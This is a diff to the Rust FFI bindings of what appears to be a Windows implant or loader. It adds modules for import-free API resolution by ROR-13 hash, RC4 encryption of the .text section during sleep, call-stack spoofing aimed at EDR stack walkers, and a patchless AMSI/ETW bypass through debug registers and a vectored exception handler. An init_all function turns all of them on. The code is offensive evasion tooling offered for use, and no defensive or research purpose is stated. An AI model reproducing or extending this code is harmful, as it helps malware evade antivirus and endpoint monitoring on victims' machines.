@@ -28,7 +28,7 @@ use std::ffi::CString;
 
 // Link to the native library compiled by build.rs
 #[cfg(target_os = "windows")]
-#[link(name = "ztl_native", kind = "static")]
+#[link(name = "ztl_native_v2", kind = "static")]
 extern "C" {
     fn unhook_ntdll() -> i32;
     fn unhook_ntdll_from_knowndlls() -> i32;
@@ -309,7 +309,7 @@ mod tests {
 // =============================================================================
 
 #[cfg(target_os = "windows")]
-#[link(name = "ztl_native", kind = "static")]
+#[link(name = "ztl_native_v2", kind = "static")]
 extern "C" {
     // Direct syscalls initialization
     fn init_direct_syscalls() -> i32;
@@ -351,6 +351,166 @@ extern "C" {
     ) -> i32;
     
     fn direct_NtClose(handle: *mut std::ffi::c_void) -> i32;
+}
+
+// =============================================================================
+// PEB RESOLVER (Module 5 — Import-free API resolution)
+// =============================================================================
+
+#[cfg(target_os = "windows")]
+#[link(name = "ztl_native_v2", kind = "static")]
+extern "C" {
+    fn peb_resolver_init() -> i32;
+    fn peb_resolver_is_ready() -> i32;
+    fn peb_resolve_api(dll_hash: u32, func_hash: u32) -> *mut std::ffi::c_void;
+    fn peb_resolve_ntdll(func_hash: u32) -> *mut std::ffi::c_void;
+    fn peb_resolve_kernel32(func_hash: u32) -> *mut std::ffi::c_void;
+    fn peb_resolve_any(func_hash: u32) -> *mut std::ffi::c_void;
+    fn peb_hash_ascii(s: *const i8) -> u32;
+}
+
+/// PEB Resolver — import-free API resolution via PEB walk
+///
+/// Resolves APIs by ROR-13 hash instead of name strings.
+/// Eliminates GetProcAddress from import table entirely.
+pub mod peb_resolver {
+    use super::*;
+    use std::ffi::CString;
+
+    /// Pre-computed DLL hashes (Unicode ROR-13)
+    pub const H_NTDLL: u32    = 0x3CFA685D;
+    pub const H_KERNEL32: u32 = 0x6A4ABC5B;
+    pub const H_ADVAPI32: u32 = 0x334A7854;
+
+    /// Pre-computed function hashes (ASCII ROR-13)
+    pub const H_NT_ALLOCATE_VIRTUAL_MEMORY: u32  = 0xF783B8EC;
+    pub const H_NT_PROTECT_VIRTUAL_MEMORY: u32   = 0x50E92888;
+    pub const H_NT_FREE_VIRTUAL_MEMORY: u32      = 0x2802C609;
+    pub const H_NT_WRITE_VIRTUAL_MEMORY: u32     = 0xC3170192;
+    pub const H_NT_CREATE_THREAD_EX: u32         = 0x64DC7453;
+    pub const H_NT_CLOSE: u32                    = 0x40D6E69D;
+    pub const H_NT_DELAY_EXECUTION: u32          = 0xF5A6C4C2;
+    pub const H_NT_WAIT_FOR_SINGLE_OBJECT: u32   = 0xE8AC1B63;
+    pub const H_NT_QUEUE_APC_THREAD: u32         = 0x0A6664B8;
+    pub const H_VIRTUAL_ALLOC: u32               = 0x4C0DACC9;
+    pub const H_VIRTUAL_PROTECT: u32             = 0xC38AE110;
+    pub const H_LOAD_LIBRARY_A: u32              = 0x726774C0;
+    pub const H_SYSTEM_FUNCTION_032: u32         = 0xE58C8805;
+
+    /// Initialize the PEB resolver (caches ntdll + kernel32 bases)
+    pub fn init() -> bool {
+        #[cfg(target_os = "windows")]
+        unsafe { peb_resolver_init() != 0 }
+        #[cfg(not(target_os = "windows"))]
+        false
+    }
+
+    /// Check if resolver is ready
+    pub fn is_ready() -> bool {
+        #[cfg(target_os = "windows")]
+        unsafe { peb_resolver_is_ready() != 0 }
+        #[cfg(not(target_os = "windows"))]
+        false
+    }
+
+    /// Resolve API by DLL hash + function hash
+    pub fn resolve(dll_hash: u32, func_hash: u32) -> Option<*mut std::ffi::c_void> {
+        #[cfg(target_os = "windows")]
+        unsafe {
+            let ptr = peb_resolve_api(dll_hash, func_hash);
+            if ptr.is_null() { None } else { Some(ptr) }
+        }
+        #[cfg(not(target_os = "windows"))]
+        { let _ = (dll_hash, func_hash); None }
+    }
+
+    /// Resolve from ntdll by function hash
+    pub fn resolve_ntdll(func_hash: u32) -> Option<*mut std::ffi::c_void> {
+        #[cfg(target_os = "windows")]
+        unsafe {
+            let ptr = peb_resolve_ntdll(func_hash);
+            if ptr.is_null() { None } else { Some(ptr) }
+        }
+        #[cfg(not(target_os = "windows"))]
+        { let _ = func_hash; None }
+    }
+
+    /// Resolve from kernel32 by function hash
+    pub fn resolve_kernel32(func_hash: u32) -> Option<*mut std::ffi::c_void> {
+        #[cfg(target_os = "windows")]
+        unsafe {
+            let ptr = peb_resolve_kernel32(func_hash);
+            if ptr.is_null() { None } else { Some(ptr) }
+        }
+        #[cfg(not(target_os = "windows"))]
+        { let _ = func_hash; None }
+    }
+
+    /// Compute ROR-13 hash of a function name at runtime
+    pub fn hash_name(name: &str) -> u32 {
+        #[cfg(target_os = "windows")]
+        {
+            if let Ok(cstr) = CString::new(name) {
+                unsafe { peb_hash_ascii(cstr.as_ptr()) }
+            } else {
+                0
+            }
+        }
+        #[cfg(not(target_os = "windows"))]
+        { let _ = name; 0 }
+    }
+}
+
+// =============================================================================
+// FOLIAGE SLEEP (Module 4 — APC-based sleep obfuscation)
+// =============================================================================
+
+#[cfg(target_os = "windows")]
+#[link(name = "ztl_native_v2", kind = "static")]
+extern "C" {
+    fn foliage_init() -> i32;
+    fn foliage_obfuscated_sleep(ms: u32);
+    fn foliage_cleanup();
+    fn foliage_is_active() -> i32;
+}
+
+/// Foliage Sleep — APC-based sleep obfuscation
+///
+/// Encrypts .text section with RC4 during sleep.
+/// Combined with GhostStack for full sleep stealth.
+pub mod foliage {
+    #[allow(unused_imports)]
+    use super::*;
+
+    /// Initialize foliage sleep (locates .text, resolves APIs via PEB walk)
+    pub fn init() -> bool {
+        #[cfg(target_os = "windows")]
+        unsafe { foliage_init() != 0 }
+        #[cfg(not(target_os = "windows"))]
+        false
+    }
+
+    /// Perform obfuscated sleep — encrypts .text, spoofs stack, waits, decrypts
+    pub fn sleep(ms: u32) {
+        #[cfg(target_os = "windows")]
+        unsafe { foliage_obfuscated_sleep(ms); }
+        #[cfg(not(target_os = "windows"))]
+        { let _ = ms; std::thread::sleep(std::time::Duration::from_millis(ms as u64)); }
+    }
+
+    /// Clean up resources
+    pub fn cleanup() {
+        #[cfg(target_os = "windows")]
+        unsafe { foliage_cleanup(); }
+    }
+
+    /// Check if foliage is active
+    pub fn is_active() -> bool {
+        #[cfg(target_os = "windows")]
+        unsafe { foliage_is_active() != 0 }
+        #[cfg(not(target_os = "windows"))]
+        false
+    }
 }
 
 /// Direct syscalls module
@@ -589,19 +749,441 @@ pub mod direct_syscall {
     }
 }
 
-/// Initialize all native stealth modules including direct syscalls
+
+// =============================================================================
+// GHOSTSTACK -- Call Stack Spoofing (Module 1)
+// =============================================================================
+// Replaces the thread's real call stack with synthetic frames pointing to
+// ntdll!RtlUserThreadStart -> kernel32!BaseThreadInitThunk before any
+// wait/sleep. Makes every sleeping thread look legitimate to EDR stack
+// walkers (Process Hacker, ETW StackWalk, Get-InjectedThread).
+//
+// Architecture: x64 Windows only.
+// Implementation: C helper (ghoststack.c) + x64 ASM stubs (ghoststack.S).
+// =============================================================================
+
+#[cfg(target_os = "windows")]
+#[link(name = "ztl_native_v2", kind = "static")]
+extern "C" {
+    /// Initialize GhostStack engine -- resolves gadget addresses from
+    /// ntdll.dll and kernel32.dll, allocates heap backup buffer.
+    /// Returns 0 on success, -1 on failure.
+    fn ghost_stack_init() -> i32;
+
+    /// Spoof the call stack before entering a wait/sleep.
+    /// Saves real stack to heap, overwrites with synthetic frames.
+    /// Returns 0 on success, -1 on failure.
+    fn ghost_stack_spoof() -> i32;
+
+    /// Restore the real call stack after waking from wait/sleep.
+    /// Copies saved stack data back from heap backup.
+    /// Returns 0 on success, -1 on failure.
+    fn ghost_stack_restore() -> i32;
+
+    /// Free heap backup buffer and reset all state.
+    fn ghost_stack_cleanup();
+
+    /// Check if GhostStack is initialized and ready.
+    /// Returns 1 if ready, 0 if not.
+    fn ghost_stack_is_ready() -> i32;
+}
+
+/// GhostStack call stack spoofing module
+///
+/// Provides safe Rust wrappers around the native C/ASM GhostStack engine.
+/// Use this to make sleeping threads appear legitimate to EDR tools.
+///
+/// # Usage
+///
+/// ```rust,ignore
+/// use crate::native::ghoststack;
+///
+/// // Initialize once at startup
+/// ghoststack::init();
+///
+/// // Before sleeping
+/// ghoststack::spoof();
+/// // ... WaitForSingleObject / NtDelayExecution / sleep ...
+/// ghoststack::restore();
+///
+/// // At shutdown
+/// ghoststack::cleanup();
+/// ```
+pub mod ghoststack {
+    /// Initialize the GhostStack engine.
+    ///
+    /// Resolves gadget addresses from ntdll.dll and kernel32.dll:
+    /// - RtlUserThreadStart (thread root frame)
+    /// - BaseThreadInitThunk (thread init frame)
+    /// - WaitForSingleObjectEx (legitimate sleep frame)
+    /// - RET gadget (0xC3 inside ntdll .text section)
+    ///
+    /// Also allocates a heap buffer for stack backup/restore.
+    ///
+    /// Must be called once before any spoof/restore calls.
+    /// Returns true on success.
+    #[cfg(target_os = "windows")]
+    pub fn init() -> bool {
+        // SAFETY: ghost_stack_init is a C function that:
+        // - Calls GetModuleHandleA (safe, no telemetry)
+        // - Calls GetProcAddress (safe, standard Win32)
+        // - Scans PE .text section for RET gadget (read-only memory scan)
+        // - Calls VirtualAlloc for backup buffer (standard allocation)
+        // All operations are safe and cannot cause undefined behavior.
+        unsafe {
+            let result = super::ghost_stack_init();
+            if result == 0 {
+                log::info!("[GhostStack] Initialized -- gadgets resolved, backup buffer allocated");
+                true
+            } else {
+                log::error!("[GhostStack] Initialization failed (could not resolve gadgets)");
+                false
+            }
+        }
+    }
+
+    #[cfg(not(target_os = "windows"))]
+    pub fn init() -> bool {
+        log::debug!("[GhostStack] Not available on this platform");
+        false
+    }
+
+    /// Spoof the call stack before entering a wait/sleep.
+    ///
+    /// This function:
+    /// 1. Saves the current RSP, RBP, and return address
+    /// 2. Backs up the stack region to a heap buffer
+    /// 3. Overwrites the stack with synthetic frames:
+    ///    WaitForSingleObjectEx -> BaseThreadInitThunk -> RtlUserThreadStart
+    ///
+    /// After this call, any stack walker will see a legitimate sleeping thread.
+    ///
+    /// Returns true on success.
+    #[cfg(target_os = "windows")]
+    pub fn spoof() -> bool {
+        // SAFETY: ghost_stack_spoof reads/writes our own thread's stack.
+        // The backup buffer was allocated in init(). Stack writes are to
+        // memory we own. The function is not re-entrant (single thread use).
+        unsafe {
+            let result = super::ghost_stack_spoof();
+            if result == 0 {
+                log::debug!("[GhostStack] Stack spoofed -- synthetic frames written");
+                true
+            } else {
+                log::warn!("[GhostStack] Spoof failed (not initialized?)");
+                false
+            }
+        }
+    }
+
+    #[cfg(not(target_os = "windows"))]
+    pub fn spoof() -> bool { false }
+
+    /// Restore the real call stack after waking from wait/sleep.
+    ///
+    /// Copies the saved stack data from the heap backup back to the
+    /// original stack location. Must be called after every spoof()
+    /// before the function returns, or the real return address will
+    /// be lost and the thread will crash.
+    ///
+    /// Returns true on success.
+    #[cfg(target_os = "windows")]
+    pub fn restore() -> bool {
+        // SAFETY: ghost_stack_restore copies from our heap backup
+        // (allocated in init()) back to the stack address captured
+        // by spoof(). Both addresses are valid and owned by us.
+        unsafe {
+            let result = super::ghost_stack_restore();
+            if result == 0 {
+                log::debug!("[GhostStack] Stack restored -- real frames recovered");
+                true
+            } else {
+                log::warn!("[GhostStack] Restore failed");
+                false
+            }
+        }
+    }
+
+    #[cfg(not(target_os = "windows"))]
+    pub fn restore() -> bool { false }
+
+    /// Free the heap backup buffer and reset all state.
+    ///
+    /// Zeros the backup buffer before freeing to prevent memory forensics
+    /// from recovering the real stack contents.
+    #[cfg(target_os = "windows")]
+    pub fn cleanup() {
+        // SAFETY: ghost_stack_cleanup frees our heap buffer via VirtualFree
+        // and zeroes the global context. Safe to call multiple times.
+        unsafe {
+            super::ghost_stack_cleanup();
+            log::info!("[GhostStack] Cleaned up -- backup buffer freed");
+        }
+    }
+
+    #[cfg(not(target_os = "windows"))]
+    pub fn cleanup() {}
+
+    /// Check if GhostStack is initialized and ready for use.
+    #[cfg(target_os = "windows")]
+    pub fn is_ready() -> bool {
+        // SAFETY: ghost_stack_is_ready reads a single bool field. No side effects.
+        unsafe { super::ghost_stack_is_ready() == 1 }
+    }
+
+    #[cfg(not(target_os = "windows"))]
+    pub fn is_ready() -> bool { false }
+}
+
+// =============================================================================
+// HWBP BYPASS -- Patchless AMSI/ETW Bypass (Module 2)
+// =============================================================================
+// Uses CPU debug registers (DR0-DR3) and a Vectored Exception Handler to
+// intercept AmsiScanBuffer and EtwEventWrite WITHOUT patching any memory.
+// EDR integrity scanners see clean, untouched DLL bytes.
+//
+// DR0 = AmsiScanBuffer (AMSI bypass)
+// DR1 = EtwEventWrite (ETW bypass)
+// DR2 = EtwEventWriteEx (ETW extended bypass)
+//
+// Implementation: C (hwbp_bypass.c) -- no ASM needed, uses Get/SetThreadContext.
+// =============================================================================
+
+#[cfg(target_os = "windows")]
+#[link(name = "ztl_native_v2", kind = "static")]
+extern "C" {
+    /// Install hardware breakpoint bypass for AmsiScanBuffer.
+    /// DR0 = AmsiScanBuffer address. VEH returns S_OK + AMSI_RESULT_CLEAN.
+    /// Returns 0=success, -1=amsi not loaded, -2=func not found, -3=ctx failed.
+    fn hwbp_install_amsi_bypass() -> i32;
+
+    /// Install hardware breakpoint bypass for EtwEventWrite.
+    /// DR1 = EtwEventWrite address. VEH returns ERROR_SUCCESS.
+    /// Returns 0=success, -1=ntdll not found, -2=func not found, -3=ctx failed.
+    fn hwbp_install_etw_bypass() -> i32;
+
+    /// Install hardware breakpoint bypass for EtwEventWriteEx.
+    /// DR2 = EtwEventWriteEx address. VEH returns ERROR_SUCCESS.
+    /// Returns 0=success, negative=failure.
+    fn hwbp_install_etw_ex_bypass() -> i32;
+
+    /// Remove all hardware breakpoints and unregister VEH.
+    fn hwbp_remove_all();
+
+    /// Get bypass status bitmask: bit0=AMSI, bit1=ETW, bit2=ETW_Ex.
+    fn hwbp_get_status() -> i32;
+}
+
+/// Hardware Breakpoint AMSI/ETW bypass module
+///
+/// Provides patchless bypass of AMSI and ETW using CPU debug registers.
+/// Unlike memory patching (which modifies DLL bytes and can be detected by
+/// integrity scanners), this approach uses hardware breakpoints that live
+/// entirely in CPU registers -- invisible to memory scans.
+///
+/// # How It Works
+///
+/// 1. Sets DR0/DR1/DR2 to function entry addresses
+/// 2. CPU raises EXCEPTION_SINGLE_STEP when function executes
+/// 3. VEH catches exception, sets RAX=0 (success), simulates RET
+/// 4. Function "returns success" without executing a single instruction
+///
+/// # Usage
+///
+/// ```rust,ignore
+/// use crate::native::hwbp_bypass;
+///
+/// // Install all bypasses at startup
+/// hwbp_bypass::install_all();
+///
+/// // Check status
+/// if hwbp_bypass::is_active() {
+///     println!("AMSI/ETW bypassed via hardware breakpoints");
+/// }
+///
+/// // Cleanup at shutdown
+/// hwbp_bypass::remove_all();
+/// ```
+pub mod hwbp_bypass {
+
+    /// Install patchless AMSI bypass via hardware breakpoint on DR0.
+    ///
+    /// Sets DR0 = address of AmsiScanBuffer, configures DR7 for execution breakpoint.
+    /// When AmsiScanBuffer is called, VEH intercepts and returns S_OK with AMSI_RESULT_CLEAN.
+    ///
+    /// Returns true on success, false on failure.
+    /// Returns true if AMSI is not loaded (nothing to bypass = success).
+    #[cfg(target_os = "windows")]
+    pub fn install_amsi() -> bool {
+        // SAFETY: hwbp_install_amsi_bypass:
+        // - Calls GetModuleHandleA("amsi.dll") -- no telemetry
+        // - Calls GetProcAddress for AmsiScanBuffer
+        // - Calls Get/SetThreadContext to set DR0
+        // - Calls AddVectoredExceptionHandler to register VEH
+        // All standard Win32 operations, no undefined behavior.
+        unsafe {
+            let result = super::hwbp_install_amsi_bypass();
+            match result {
+                0 => {
+                    log::info!("[HWBP] AMSI bypass installed (DR0 = AmsiScanBuffer)");
+                    true
+                }
+                -1 => {
+                    log::info!("[HWBP] amsi.dll not loaded -- no bypass needed");
+                    true  // not loaded = already "bypassed"
+                }
+                -2 => {
+                    log::warn!("[HWBP] AmsiScanBuffer not found in amsi.dll");
+                    false
+                }
+                _ => {
+                    log::error!("[HWBP] AMSI bypass failed: thread context error ({})", result);
+                    false
+                }
+            }
+        }
+    }
+
+    #[cfg(not(target_os = "windows"))]
+    pub fn install_amsi() -> bool {
+        log::debug!("[HWBP] AMSI not applicable on this platform");
+        true
+    }
+
+    /// Install patchless ETW bypass via hardware breakpoint on DR1.
+    ///
+    /// Sets DR1 = address of EtwEventWrite. When EtwEventWrite is called,
+    /// VEH intercepts and returns ERROR_SUCCESS (0) -- no events written.
+    ///
+    /// Returns true on success.
+    #[cfg(target_os = "windows")]
+    pub fn install_etw() -> bool {
+        // SAFETY: Same as install_amsi -- standard Win32 calls only.
+        unsafe {
+            let result = super::hwbp_install_etw_bypass();
+            match result {
+                0 => {
+                    log::info!("[HWBP] ETW bypass installed (DR1 = EtwEventWrite)");
+                    true
+                }
+                -2 => {
+                    log::warn!("[HWBP] EtwEventWrite not found in ntdll");
+                    false
+                }
+                _ => {
+                    log::error!("[HWBP] ETW bypass failed: error {}", result);
+                    false
+                }
+            }
+        }
+    }
+
+    #[cfg(not(target_os = "windows"))]
+    pub fn install_etw() -> bool {
+        log::debug!("[HWBP] ETW not applicable on this platform");
+        true
+    }
+
+    /// Install patchless ETW Extended bypass via hardware breakpoint on DR2.
+    ///
+    /// Optional -- EtwEventWriteEx may not exist on all Windows versions.
+    /// Returns true on success, true if function not found (non-critical).
+    #[cfg(target_os = "windows")]
+    pub fn install_etw_ex() -> bool {
+        // SAFETY: Same pattern as above.
+        unsafe {
+            let result = super::hwbp_install_etw_ex_bypass();
+            match result {
+                0 => {
+                    log::info!("[HWBP] ETW Ex bypass installed (DR2 = EtwEventWriteEx)");
+                    true
+                }
+                -2 => {
+                    log::debug!("[HWBP] EtwEventWriteEx not found (optional, non-critical)");
+                    true  // non-critical
+                }
+                _ => {
+                    log::warn!("[HWBP] ETW Ex bypass failed: error {}", result);
+                    false
+                }
+            }
+        }
+    }
+
+    #[cfg(not(target_os = "windows"))]
+    pub fn install_etw_ex() -> bool { true }
+
+    /// Install all available hardware breakpoint bypasses.
+    ///
+    /// Installs AMSI (DR0) + ETW (DR1) + ETW Ex (DR2) in sequence.
+    /// Returns true if at least AMSI and ETW bypasses succeeded.
+    pub fn install_all() -> bool {
+        let amsi_ok = install_amsi();
+        let etw_ok = install_etw();
+        let _etw_ex_ok = install_etw_ex();  // optional
+
+        if amsi_ok && etw_ok {
+            log::info!("[HWBP] All patchless bypasses installed");
+        }
+
+        amsi_ok && etw_ok
+    }
+
+    /// Remove all hardware breakpoints, unregister VEH, and remove DR concealment hook.
+    ///
+    /// Clears DR0-DR3, removes the vectored exception handler, restores
+    /// NtGetContextThread to its original state.
+    /// Safe to call multiple times.
+    #[cfg(target_os = "windows")]
+    pub fn remove_all() {
+        // SAFETY: hwbp_remove_all clears debug registers via SetThreadContext,
+        // calls RemoveVectoredExceptionHandler, and restores NtGetContextThread.
+        // All are safe Win32 calls.
+        unsafe {
+            super::hwbp_remove_all();
+            log::info!("[HWBP] All hardware breakpoints removed, VEH unregistered, DR hook restored");
+        }
+    }
+
+    #[cfg(not(target_os = "windows"))]
+    pub fn remove_all() {}
+
+    /// Get the current bypass status as a bitmask.
+    ///
+    /// Returns:
+    /// - bit 0 (1): AMSI bypass active (DR0 = AmsiScanBuffer)
+    /// - bit 1 (2): ETW bypass active (DR1 = EtwEventWrite)
+    /// - bit 2 (4): ETW Ex bypass active (DR2 = EtwEventWriteEx)
+    /// - bit 3 (8): DR concealment hook active (NtGetContextThread hooked)
+    /// - 0: nothing active
+    #[cfg(target_os = "windows")]
+    pub fn status() -> u32 {
+        // SAFETY: hwbp_get_status reads boolean flags. No side effects.
+        unsafe { super::hwbp_get_status() as u32 }
+    }
+
+    #[cfg(not(target_os = "windows"))]
+    pub fn status() -> u32 { 0 }
+
+    /// Check if any hardware breakpoint bypass is active.
+    pub fn is_active() -> bool {
+        status() > 0
+    }
+}
+
+/// Initialize all native stealth modules including direct syscalls, GhostStack, and HWBP bypass
 pub fn init_all() -> bool {
     log::info!("[Native] Initializing ALL native stealth modules...");
-    
+
     // First init unhooking
     let unhook_ok = init();
-    
+
     // Then init direct syscalls
     #[cfg(target_os = "windows")]
     {
         let syscall_count = direct_syscall::init();
         log::info!("[Native] Direct syscalls: {} resolved", syscall_count);
-        
+
         // Log some SSNs for verification
         if let Some(ssn) = direct_syscall::get_syscall_number("NtAllocateVirtualMemory") {
             log::info!("[Native] NtAllocateVirtualMemory SSN: 0x{:X}", ssn);
@@ -609,7 +1191,35 @@ pub fn init_all() -> bool {
         if let Some(ssn) = direct_syscall::get_syscall_number("NtProtectVirtualMemory") {
             log::info!("[Native] NtProtectVirtualMemory SSN: 0x{:X}", ssn);
         }
+
+        // Init GhostStack (call stack spoofing)
+        if ghoststack::init() {
+            log::info!("[Native] GhostStack initialized -- stack spoofing available");
+        } else {
+            log::warn!("[Native] GhostStack init failed -- stack spoofing unavailable");
+        }
+
+        // Init HWBP bypass (patchless AMSI/ETW bypass)
+        if hwbp_bypass::install_all() {
+            log::info!("[Native] HWBP bypass initialized -- patchless AMSI/ETW active");
+        } else {
+            log::warn!("[Native] HWBP bypass partially failed -- falling back to memory patches");
+        }
+
+        // Init PEB resolver (import-free API resolution)
+        if peb_resolver::init() {
+            log::info!("[Native] PEB resolver initialized -- import-free API resolution active");
+        } else {
+            log::warn!("[Native] PEB resolver init failed");
+        }
+
+        // Init Foliage sleep (APC-based sleep obfuscation)
+        if foliage::init() {
+            log::info!("[Native] Foliage sleep initialized -- .text encryption during sleep active");
+        } else {
+            log::warn!("[Native] Foliage sleep init failed -- falling back to standard sleep");
+        }
     }
-    
+
     unhook_ok
 }
